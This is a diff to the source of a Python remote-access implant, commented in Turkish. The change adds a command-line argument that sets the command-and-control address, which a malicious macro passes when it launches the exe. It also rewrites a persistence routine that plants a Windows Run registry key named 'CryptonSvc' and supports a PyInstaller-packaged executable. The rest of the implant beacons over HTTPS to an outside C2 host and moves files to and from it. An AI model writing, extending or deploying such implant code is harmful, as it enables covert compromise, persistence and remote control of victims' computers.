@@ -31,6 +31,7 @@ import urllib.request
 import urllib.error
 
 C2_HOST = "{{C2_HOST}}"
+C2_URL_ARG = ""         # makro exe'yi baslatirken C2 URL'sini parametre verir
 C2_PORT = 8443          # HTTPS beacon
 HTTP_PORT = 8080        # dosya indirme / yukleme (implant.py burada)
 BEACON_INTERVAL = 5     # saniye
@@ -232,20 +233,32 @@ def fetch_file(name):
 def persist():
     try:
         import winreg
-        py = sys.executable.replace("python.exe", "pythonw.exe")
-        if not os.path.exists(py):
-            py = sys.executable
-        me = os.path.abspath(__file__)
+        if getattr(sys, "frozen", False):
+            me = sys.executable          # PyInstaller exe
+        else:
+            me = os.path.abspath(__file__)
+        val = f'"{me}" "{C2_URL_ARG}"' if C2_URL_ARG else f'"{me}"'
         key = winreg.OpenKey(
             winreg.HKEY_CURRENT_USER,
             r"Software\Microsoft\Windows\CurrentVersion\Run", 0,
             winreg.KEY_SET_VALUE)
-        winreg.SetValueEx(key, "CryptonSvc", 0, winreg.REG_SZ,
-                          f'"{py}" "{me}"')
+        winreg.SetValueEx(key, "CryptonSvc", 0, winreg.REG_SZ, val)
         winreg.CloseKey(key)
-        return f"kalicilik kuruldu: {py} {me}"
+        return f"kalicilik kuruldu: {val}"
     except Exception as e:
         return f"persist hata: {e}"
+
+
+def apply_c2_arg():
+    """argv[1] ile gelen C2 adresini uygula (exe ve .py icin ortak)."""
+    global C2_HOST, C2_URL_ARG
+    if len(sys.argv) > 1:
+        C2_URL_ARG = sys.argv[1]
+        from urllib.parse import urlparse
+        if C2_URL_ARG.startswith("http"):
+            C2_HOST = urlparse(C2_URL_ARG).hostname or C2_HOST
+        else:
+            C2_HOST = C2_URL_ARG.split("/")[0]
 
 
 # ---------------- ana dongu ----------------
@@ -311,6 +324,7 @@ def run():
 
 if __name__ == "__main__":
     try:
+        apply_c2_arg()
         os.makedirs(APP_DIR, exist_ok=True)
         run()
     except KeyboardInterrupt:
